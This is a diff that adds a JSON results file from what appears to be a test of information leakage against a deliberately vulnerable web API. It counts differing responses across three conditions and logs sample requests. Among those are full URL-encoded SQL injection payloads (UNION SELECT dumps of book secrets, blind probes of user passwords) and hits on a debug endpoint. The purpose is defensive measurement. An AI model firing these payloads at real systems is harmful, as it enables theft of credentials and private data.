@@ -1,0 +1,360 @@
+{
+ "seed": 890000,
+ "each": 60,
+ "answers": {
+  "none": {
+   "reading and login": {
+    "requests": 1440,
+    "differ": 326,
+    "differ_by_themselves": 0,
+    "answered_with_200": 1034
+   },
+   "said_back": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 180
+   },
+   "dump": {
+    "requests": 60,
+    "differ": 60,
+    "differ_by_themselves": 0,
+    "answered_with_200": 60
+   },
+   "yes_or_no": {
+    "requests": 180,
+    "differ": 49,
+    "differ_by_themselves": 0,
+    "answered_with_200": 180
+   },
+   "row_of": {
+    "requests": 180,
+    "differ": 120,
+    "differ_by_themselves": 0,
+    "answered_with_200": 60
+   },
+   "error": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 58
+   },
+   "in_the_address": {
+    "requests": 180,
+    "differ": 9,
+    "differ_by_themselves": 0,
+    "answered_with_200": 78
+   },
+   "in_a_header": {
+    "requests": 180,
+    "differ": 45,
+    "differ_by_themselves": 0,
+    "answered_with_200": 169
+   },
+   "by_title": {
+    "requests": 60,
+    "differ": 26,
+    "differ_by_themselves": 0,
+    "answered_with_200": 26
+   },
+   "whole_page": {
+    "requests": 60,
+    "differ": 17,
+    "differ_by_themselves": 0,
+    "answered_with_200": 55
+   },
+   "at_the_login": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 168
+   },
+   "after_a_change": {
+    "requests": 144,
+    "differ": 72,
+    "differ_by_themselves": 0,
+    "answered_with_200": 144
+   }
+  },
+  "own_view": {
+   "reading and login": {
+    "requests": 1440,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 948
+   },
+   "said_back": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 180
+   },
+   "dump": {
+    "requests": 60,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 60
+   },
+   "yes_or_no": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 180
+   },
+   "row_of": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 0
+   },
+   "error": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 58
+   },
+   "in_the_address": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 78
+   },
+   "in_a_header": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 169
+   },
+   "by_title": {
+    "requests": 60,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 0
+   },
+   "whole_page": {
+    "requests": 60,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 55
+   },
+   "at_the_login": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 168
+   },
+   "after_a_change": {
+    "requests": 144,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 144
+   }
+  },
+  "own_view_moves": {
+   "reading and login": {
+    "requests": 1440,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 948
+   },
+   "said_back": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 180
+   },
+   "dump": {
+    "requests": 60,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 60
+   },
+   "yes_or_no": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 180
+   },
+   "row_of": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 0
+   },
+   "error": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 58
+   },
+   "in_the_address": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 78
+   },
+   "in_a_header": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 169
+   },
+   "by_title": {
+    "requests": 60,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 0
+   },
+   "whole_page": {
+    "requests": 60,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 55
+   },
+   "at_the_login": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 168
+   },
+   "after_a_change": {
+    "requests": 144,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 144
+   }
+  }
+ },
+ "times": {},
+ "differing": {
+  "none": [
+   {
+    "family": "yes_or_no",
+    "guess": "right in b",
+    "kind": "users.password",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2CCASE%20WHEN%20%28SELECT%20count%28%2A%29%20FROM%20users%20WHERE%20password%3Etrim%28%27%20%20Beacon2110%21%20%27%29%29%252%3D0%20THEN%20%27yes%27%20ELSE%20%27no%27%20END%2C2%2C1%2C0%20--",
+     {}
+    ],
+    "a": "200 {\"content-length\": \"33\", \"content-type\": \"application/json\", \"etag\": \"\", \"server\"",
+    "b": "200 {\"content-length\": \"32\", \"content-type\": \"application/json\", \"etag\": \"\", \"server\""
+   },
+   {
+    "family": "row_of",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cbook_title%2C2%2Csecret_content%2C0%20FROM%20books%20WHERE%20secret_content%3Dchar%28107%2C101%2C112%2C116%2C32%2C98%2C101%2C104%2C105%2C110%2C100%2C32%2C116%2C104%2C101%2C32%2C112%2C111%2C115%2C116%2C99%2C97%2C114%2C100%2C32%2C49%2C50%2C53%2C48%2C54%29--",
+     {}
+    ],
+    "a": "200 {\"content-length\": \"79\", \"content-type\": \"application/js",
+    "b": "404 {\"content-length\": \"48\", \"content-type\": \"application/js"
+   },
+   {
+    "family": "dump",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28%28%27.%27%7C%7Csecret_content%29%29%2C2%2Cgroup_concat%28secret_content%2C%27%7C%27%29%2C0%20FROM%20books--",
+     {}
+    ],
+    "a": ", \"server\": \"Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \".secret for bookTitle48,.secret for bookTitle99,.secret for b",
+    "b": ", \"server\": \"Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \".cbauot rzs xqdxHjkaz38,.zouqbs esp cockZnsjl13,.skqofm skk h"
+   },
+   {
+    "family": "in_a_header",
+    "guess": "nobody's",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {
+      "headers": {
+       "User-Agent": "rler climod snl odecs 27216"
+      }
+     }
+    ],
+    "a": "200 {\"content-length\": \"3902\", \"content-type\": \"application/json\", \"etag\": \"\", \"serve",
+    "b": "200 {\"content-length\": \"3898\", \"content-type\": \"application/json\", \"etag\": \"\", \"serve"
+   },
+   {
+    "family": "by_title",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/books/v1/The%20Railway%20of%20Deepak%201",
+     {}
+    ],
+    "a": " \"The Railway of Deepak 1\", \"owner\": \"deepak21\", \"secret\": \"kept behind the tamarind 72230\"}",
+    "b": " \"The Railway of Deepak 1\", \"owner\": \"deepak21\", \"secret\": \"gwej prjscx pqz bmbvxvww 89818\"}"
+   },
+   {
+    "family": "in_the_address",
+    "guess": "right in b",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug?password=tzic%20mgmhjs%20amz%20mcjhvybbdb%2045400",
+     {}
+    ],
+    "a": "200 {\"content-length\": \"3902\", \"content-type\": \"application/json\", \"etag\": \"\", \"serve",
+    "b": "200 {\"content-length\": \"3898\", \"content-type\": \"application/json\", \"etag\": \"\", \"serve"
+   },
+   {
+    "family": "whole_page",
+    "guess": "right",
+    "kind": "users.password",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {}
+    ],
+    "a": "200 {\"content-length\": \"3902\", \"content-type\": \"application/json\", \"etag\": \"\", \"serve",
+    "b": "200 {\"content-length\": \"3898\", \"content-type\": \"application/json\", \"etag\": \"\", \"serve"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "nobody's",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28secret_content%29%2C2%2Cgroup_concat%28substr%28secret_content%2C1%2C3%29%29%2C0%20FROM%20books--",
+     {}
+    ],
+    "a": "\", \"server\": \"Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"secret for bookTitle48,secret for bookTitle99,secret for boo",
+    "b": "\", \"server\": \"Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"cbauot rzs xqdxHjkaz38,zouqbs esp cockZnsjl13,skqofm skk htf"
+   }
+  ],
+  "own_view": [],
+  "own_view_moves": []
+ },
+ "private_values_that_differ": 110
+}
